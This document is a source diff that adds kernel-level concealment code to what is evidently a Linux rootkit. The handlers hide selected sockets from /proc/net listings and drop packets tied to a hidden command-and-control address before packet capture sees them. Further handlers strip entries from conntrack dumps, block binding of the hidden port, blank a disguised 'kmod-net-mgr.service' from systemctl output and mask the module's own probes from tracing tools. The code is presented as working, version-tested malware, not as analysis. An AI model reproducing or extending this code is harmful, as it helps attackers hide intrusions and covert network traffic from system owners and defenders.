+static int hook_tcp4_seq_show_kp(struct pt_regs *regs)
+{
+    /* C90 (gnu89 on 3.10/4.4): all declarations before the first
+     * statement. Same sl renumbering as the ftrace backend: the iterator
+     * already ++st->num for this hidden entry; decrement so the next
+     * visible line keeps the sequence contiguous (matrix 50600858474
+     * caught the missing kprobe-side fix as a C13 gap on 3.10/4.4).
+     * regs->di = seq (first show arg); seq->private is the
+     * tcp_iter_state on every supported kernel. No sleeping here:
+     * pre_handler runs with preempt disabled. */
+    void *v = (void *)regs->si;
+    struct seq_file *seq = (struct seq_file *)regs->di;
+    struct tcp_iter_state *st;
+    struct sock *sk = v;
+    bool hide;
+
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE)
+        return 0;
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,4,0)
+    if (unlikely(sk->sk_state == TCP_NEW_SYN_RECV))
+        return 0;
+#else
+    {
+        struct tcp_iter_state *sti = seq->private;
+        if (sti && sti->state == TCP_SEQ_STATE_OPENREQ)
+            return 0;
+    }
+#endif
+    if (unlikely(sk->sk_state == TCP_TIME_WAIT))
+        hide = should_hide_twsk(sk);
+    else
+        hide = should_hide_sock(sk);
+    if (hide) {
+        st = seq->private;
+        if (st && st->num > 0)
+            st->num--;
+        return NCH_HIDE_ZERO;
+    }
+    return 0;
+}
+
+static int hook_tcp6_seq_show_kp(struct pt_regs *regs)
+{
+    /* C90: declarations first; tcp6 shares tcp_seq_start/next/stop with
+     * tcp4, so seq->private is the same tcp_iter_state (see
+     * hook_tcp4_seq_show_kp). */
+    void *v = (void *)regs->si;
+    struct seq_file *seq = (struct seq_file *)regs->di;
+    struct tcp_iter_state *st;
+    struct sock *sk = v;
+    bool hide;
+
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE)
+        return 0;
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,4,0)
+    if (unlikely(sk->sk_state == TCP_NEW_SYN_RECV))
+        return 0;
+#else
+    {
+        struct tcp_iter_state *sti = seq->private;
+        if (sti && sti->state == TCP_SEQ_STATE_OPENREQ)
+            return 0;
+    }
+#endif
+    if (unlikely(sk->sk_state == TCP_TIME_WAIT))
+        hide = should_hide_twsk(sk);
+    else
+        hide = should_hide_sock(sk);
+    if (hide) {
+        st = seq->private;
+        if (st && st->num > 0)
+            st->num--;
+        return NCH_HIDE_ZERO;
+    }
+    return 0;
+}
+
+static int hook_udp4_seq_show_kp(struct pt_regs *regs)
+{
+    void *v = (void *)regs->si;
+    struct sock *sk = v;
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE)
+        return 0;
+    return should_hide_sock(sk) ? NCH_HIDE_ZERO : 0;
+}
+
+static int hook_udp6_seq_show_kp(struct pt_regs *regs)
+{
+    void *v = (void *)regs->si;
+    struct sock *sk = v;
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE)
+        return 0;
+    return should_hide_sock(sk) ? NCH_HIDE_ZERO : 0;
+}
+
+/* P6 phase 4: unix_seq_show on the kprobe backend. Same shape as the
+ * tcp/udp handlers: the C-ABI second arg (regs->si) IS the struct
+ * sock * on <4.17, and NCH_HIDE_ZERO redirects the entry to the
+ * retq/ax=0 gadget so the row is never rendered. unix_sock_is_hidden
+ * (bound path + peer path, abstract-namespace prefix rules) is the
+ * same decision the ftrace tier makes. */
+static int hook_unix_seq_show_kp(struct pt_regs *regs)
+{
+    void *v = (void *)regs->si;
+    struct sock *sk = v;
+
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE)
+        return 0;
+    return unix_sock_is_hidden(sk) ? NCH_HIDE_ZERO : 0;
+}
+/* KP-P1 kprobe backend: packet_seq_show(seq, v) — v in si (arg 2 of
+ * seq_show(seq, v); reading dx read garbage and packet_sock_hidden
+ * dereferenced it — kernel NULL deref on CentOS7 3.10, matrix
+ * ba33cd5 cell 6). Skip the original for a hidden-socket inode so the
+ * row is never rendered. Same hlist_node-vs-sock distinction as the
+ * ftrace variant: af_packet passes &sk->sk_node, so derive the sock
+ * with hlist_entry first. */
+static int hook_packet_seq_show_kp(struct pt_regs *regs)
+{
+    void *v = (void *)regs->si;
+
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE) {
+        /* The inode table is a snapshot taken when a process hid itself;
+         * sockets opened AFTER that would leak until the next audit
+         * message refreshes the table. Every /proc/net read is rare
+         * enough that one re-scan per reader walk is cheap insurance —
+         * same refresh the ftrace backend does (matrix 50559643956 cell
+         * 3.10: netlink/raw/packet leaked because the kprobe variants
+         * skipped this refresh, so a socket created after prctl stayed
+         * invisible to the inode test for the whole test window). */
+        nch_scan_hidden_process_sockets();
+        return 0;
+    }
+    return packet_sock_hidden(hlist_entry((struct hlist_node *)v,
+                                          struct sock, sk_node))
+        ? NCH_HIDE_ZERO : 0;
+}
+static int hook_raw_seq_show_kp(struct pt_regs *regs)
+{
+    void *v = (void *)regs->si;
+    struct sock *sk = v;
+
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE) {
+        /* fresh inode table, see hook_packet_seq_show_kp */
+        nch_scan_hidden_process_sockets();
+        return 0;
+    }
+    if (packet_sock_hidden(sk) || netlink_owner_hidden(sk))
+        return NCH_HIDE_ZERO;
+    return 0;
+}
+/* KP-P3 kprobe backend: ping_v4/v6_seq_show(seq, v) — v in si (arg 2),
+ * a struct sock * (ping_get_idx/ping_get_next return the sock
+ * directly). dx was garbage: packet_sock_hidden dereferenced it. */
+static int hook_icmp_seq_show_kp(struct pt_regs *regs)
+{
+    void *v = (void *)regs->si;
+    struct sock *sk = v;
+
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE) {
+        /* fresh inode table, see hook_packet_seq_show_kp */
+        nch_scan_hidden_process_sockets();
+        return 0;
+    }
+    if (packet_sock_hidden(sk) || netlink_owner_hidden(sk))
+        return NCH_HIDE_ZERO;
+    return 0;
+}
+/* KP-P4 kprobe backend: netlink_seq_show(seq, v) — v in si (arg 2).
+ * dx was garbage: packet_sock_hidden dereferenced it — kernel NULL
+ * deref at 0x19 on CentOS7 3.10 (matrix ba33cd5 cell 6, serial log). */
+static int hook_netlink_seq_show_kp(struct pt_regs *regs)
+{
+    void *v = (void *)regs->si;
+    struct sock *sk = v;
+
+    if (!v || v == SEQ_START_TOKEN || (unsigned long)v == 1UL ||
+        (unsigned long)v < PAGE_SIZE) {
+        /* fresh inode table, see hook_packet_seq_show_kp */
+        nch_scan_hidden_process_sockets();
+        return 0;
+    }
+    if (packet_sock_hidden(sk) || netlink_owner_hidden(sk))
+        return NCH_HIDE_ZERO;
+    return 0;
+}
+
+/* P6 phase 7: inet_bind port-guard on the kprobe backend. C-ABI entry
+ * args: fd=di, umymaddr=si, addrlen=dx (x64 and int-0x80 callers reach
+ * the same sys_bind wrapper <4.17, like hiding_stat's stat family).
+ * Decision mirrors nch_inet_bind_common: AF_INET/AF_INET6 + PORT +
+ * port actually held by a hidden socket → -EADDRINUSE (mapped by the
+ * new nch_skip_eaddrinuse gadget), otherwise pass. INT3-safe: the
+ * sockaddr copy runs under pagefault_disable into a per-CPU buffer
+ * (hiding_stat pattern; no GFP_KERNEL alloc), and nch_port_in_use only
+ * takes spin_lock_bh — both non-sleeping. */
+#define NCH_BIND_SA_BUF 128     /* sockaddr_in6 = 28 bytes */
+static DEFINE_PER_CPU(char[NCH_BIND_SA_BUF], nch_bind_pcpu_buf);
+
+static notrace int hook_inet_bind_kp(struct pt_regs *regs)
+{
+    struct sockaddr __user *uaddr = (struct sockaddr __user *)regs->si;
+    int addrlen = (int)regs->dx;
+    char *buf;
+    unsigned short family;
+    unsigned short port;
+
+    if (!uaddr || addrlen < (int)sizeof(unsigned short))
+        return 0;
+
+    buf = this_cpu_ptr(nch_bind_pcpu_buf);
+    pagefault_disable();
+    if (copy_from_user(buf, uaddr, sizeof(struct sockaddr_in6)) != 0) {
+        pagefault_enable();
+        return 0;               /* fault: fail-open */
+    }
+    pagefault_enable();
+
+    family = ((struct sockaddr *)buf)->sa_family;
+    if (family == AF_INET) {
+        if (addrlen < (int)sizeof(struct sockaddr_in))
+            return 0;
+        port = ntohs(((struct sockaddr_in *)buf)->sin_port);
+    } else if (family == AF_INET6) {
+        port = ntohs(((struct sockaddr_in6 *)buf)->sin6_port);
+    } else {
+        return 0;
+    }
+
+    if (port == PORT && nch_port_in_use(PORT))
+        return -EADDRINUSE;
+    return 0;
+}
+
+/* P6 phase 8: tpacket_rcv drop-only on the kprobe backend. C-ABI entry
+ * args: skb=di, dev=si, pt=dx, orig_dev=cx. Same decision as
+ * hooked_tpacket_rcv (hidden C2 IP/port in v4 or v6 headers) but
+ * INT3-safe: NO skb_linearize (pskb_expand_head can sleep/alloc in a
+ * context we do not own) — the header read only touches the linear
+ * area (skb_headlen), and a nonlinear/truncated header fails open to
+ * the original. A hit redirects to the caller with regs->ax =
+ * NET_RX_DROP (NCH_HIDE_CUSTOM keeps the pre_handler's value), which
+ * is exactly what the ftrace tier returns for a dropped packet. */
+static notrace int hook_tpacket_rcv_kp(struct pt_regs *regs)
+{
+    struct sk_buff *skb = (struct sk_buff *)regs->di;
+    struct iphdr *iph;
+    struct ipv6hdr *ip6h;
+    unsigned int linear, hdr_len;
+    __be16 proto;
+
+    if (!skb || (unsigned long)skb < PAGE_SIZE)
+        return 0;
+
+    linear = skb_headlen(skb);
+    proto = skb->protocol;
+
+    if (proto == htons(ETH_P_IP)) {
+        if (linear < sizeof(struct iphdr) || skb->len < sizeof(struct iphdr))
+            return 0;
+        iph = ip_hdr(skb);
+        if (is_hidden_ipv4(iph->daddr) || is_hidden_ipv4(iph->saddr))
+            goto drop;
+        hdr_len = iph->ihl * 4;
+        if (iph->protocol == IPPROTO_TCP) {
+            if (linear < hdr_len + sizeof(struct tcphdr) ||
+                skb->len < hdr_len + sizeof(struct tcphdr))
+                return 0;
+            {
+                struct tcphdr *tcph = (struct tcphdr *)((u8 *)iph + hdr_len);
+                if ((is_hidden_port(ntohs(tcph->dest)) ||
+                     is_hidden_port(ntohs(tcph->source))) &&
+                    (is_hidden_ipv4(iph->saddr) || is_hidden_ipv4(iph->daddr)))
+                    goto drop;
+            }
+        } else if (iph->protocol == IPPROTO_UDP) {
+            if (linear < hdr_len + sizeof(struct udphdr) ||
+                skb->len < hdr_len + sizeof(struct udphdr))
+                return 0;
+            {
+                struct udphdr *udph = (struct udphdr *)((u8 *)iph + hdr_len);
+                if (is_hidden_port(ntohs(udph->dest)) ||
+                    is_hidden_port(ntohs(udph->source)))
+                    goto drop;
+            }
+        }
+    } else if (proto == htons(ETH_P_IPV6)) {
+        if (linear < sizeof(struct ipv6hdr) || skb->len < sizeof(struct ipv6hdr))
+            return 0;
+        ip6h = ipv6_hdr(skb);
+        if (is_hidden_ipv6(&ip6h->daddr) || is_hidden_ipv6(&ip6h->saddr))
+            goto drop;
+        if (ip6h->nexthdr == IPPROTO_TCP) {
+            if (linear < sizeof(struct ipv6hdr) + sizeof(struct tcphdr) ||
+                skb->len < sizeof(struct ipv6hdr) + sizeof(struct tcphdr))
+                return 0;
+            {
+                struct tcphdr *tcph = (struct tcphdr *)((u8 *)ip6h + sizeof(*ip6h));
+                if (is_hidden_port(ntohs(tcph->dest)) ||
+                    is_hidden_port(ntohs(tcph->source)))
+                    goto drop;
+            }
+        } else if (ip6h->nexthdr == IPPROTO_UDP) {
+            if (linear < sizeof(struct ipv6hdr) + sizeof(struct udphdr) ||
+                skb->len < sizeof(struct ipv6hdr) + sizeof(struct udphdr))
+                return 0;
+            {
+                struct udphdr *udph = (struct udphdr *)((u8 *)ip6h + sizeof(*ip6h));
+                if (is_hidden_port(ntohs(udph->dest)) ||
+                    is_hidden_port(ntohs(udph->source)))
+                    goto drop;
+            }
+        }
+    }
+    return 0;
+
+drop:
+    regs->ax = NET_RX_DROP;
+    return NCH_HIDE_CUSTOM;
+}
+
+/* P6 phase 9: ctnetlink_dump_table on the kprobe backend. The ftrace
+ * tier post-filters the skb the dump built; a kretprobe pair does the
+ * same: entry saves skb (regs->di), the ret handler filters skb->data
+ * over the returned length and skb_trims when anything was removed.
+ * filter_conntrack_messages is non-sleeping (memcmp/memmove only) so
+ * it is safe in the kretprobe trampoline context. regs->ax keeps the
+ * original return — netlink consumes skb->len, which the trim fixed. */
+struct ctnl_kret_data {
+    struct sk_buff *skb;
+};
+
+static int ctnetlink_dump_entry(struct kretprobe_instance *ri,
+                                 struct pt_regs *regs)
+{
+    struct ctnl_kret_data *d = (struct ctnl_kret_data *)ri->data;
+
+    d->skb = (struct sk_buff *)regs->di;
+    return 0;
+}
+
+static int ctnetlink_dump_ret(struct kretprobe_instance *ri,
+                               struct pt_regs *regs)
+{
+    struct ctnl_kret_data *d = (struct ctnl_kret_data *)ri->data;
+    long ret = (long)regs->ax;
+    long new_len;
+
+    if (ret > 0 && d->skb && d->skb->data) {
+        new_len = filter_conntrack_messages(d->skb->data, ret);
+        if (new_len > 0 && new_len < ret)
+            skb_trim(d->skb, (unsigned int)new_len);
+    }
     return 0;
 }
 
@@ -1093,6 +1794,16 @@ static struct ftrace_hook hooks[] = {
     HOOK("tcp6_seq_show", hook_tcp6_seq_show_kp, NULL),
     HOOK("udp4_seq_show", hook_udp4_seq_show_kp, NULL),
     HOOK("udp6_seq_show", hook_udp6_seq_show_kp, NULL),
+    HOOK("unix_seq_show", hook_unix_seq_show_kp, NULL),
+    HOOK("packet_seq_show", hook_packet_seq_show_kp, NULL),
+    HOOK("raw_seq_show", hook_raw_seq_show_kp, NULL),
+    HOOK("ping_v4_seq_show", hook_icmp_seq_show_kp, NULL),
+    HOOK("ping_v6_seq_show", hook_icmp_seq_show_kp, NULL),
+    HOOK("netlink_seq_show", hook_netlink_seq_show_kp, NULL),
+    HOOK("sys_bind", hook_inet_bind_kp, NULL),
+    HOOK("tpacket_rcv", hook_tpacket_rcv_kp, NULL),
+    KHOOK_KRET("ctnetlink_dump_table", ctnetlink_dump_entry, ctnetlink_dump_ret,
+               sizeof(struct ctnl_kret_data)),
     /* F15: D-Bus filter — blank kmod-net-mgr.service from systemctl output. */
     KHOOK_KRET("__x64_sys_recvmsg", dbus_recvmsg_entry, dbus_recvmsg_ret,
                sizeof(struct dbus_kret_data)),
@@ -1125,15 +1836,47 @@ notrace int hiding_tcp_init(void)
             nch_nl_uni_kp.addr = (kprobe_opcode_t *)a;
         }
     }
+    {
+        /* Register both names for the tracefs line filters
+         * (sd_is_hooked_symbol): kprobe_profile/kallsyms print
+         * 'netlink_dump+0x...' for addr-only probes. */
+        unsigned long a = (unsigned long)nch_nl_dump_rp.kp.addr;
+        if (a)
+            sd_protect_addr_named(a, "netlink_dump");
+    }
     if (register_kretprobe(&nch_nl_dump_rp) == 0)
         nch_nl_dump_rp_on = true;
     if (register_kprobe(&nch_nl_uni_kp) == 0)
         nch_nl_uni_on = true;
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+    /* F15 on the ftrace tier: the ftrace backend has no kretprobe table,
+     * so register the D-Bus recvmsg filter directly. __x64_sys_recvmsg
+     * takes a pt_regs pointer; dbus_recvmsg_entry dereferences it. */
+    {
+        unsigned long a = (unsigned long)resolve_sym("__x64_sys_recvmsg");
+        if (a) {
+            nch_dbus_rp.kp.symbol_name = NULL;
+            nch_dbus_rp.kp.addr = (kprobe_opcode_t *)a;
+            nch_dbus_rp.entry_handler = dbus_recvmsg_entry;
+            nch_dbus_rp.handler = dbus_recvmsg_ret;
+            nch_dbus_rp.data_size = sizeof(struct dbus_kret_data);
+            nch_dbus_rp.maxactive = 256;
+            if (register_kretprobe(&nch_dbus_rp) == 0)
+                nch_dbus_rp_on = true;
+        }
+    }
+#endif
     return 0;
 }
 
 notrace void hiding_tcp_exit(void)
 {
+#if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
+    if (nch_dbus_rp_on) {
+        unregister_kretprobe(&nch_dbus_rp);
+        nch_dbus_rp_on = false;
+    }
+#endif
     if (nch_nl_dump_rp_on) {
         unregister_kretprobe(&nch_nl_dump_rp);
         if (nch_nl_dump_rp.nmissed)
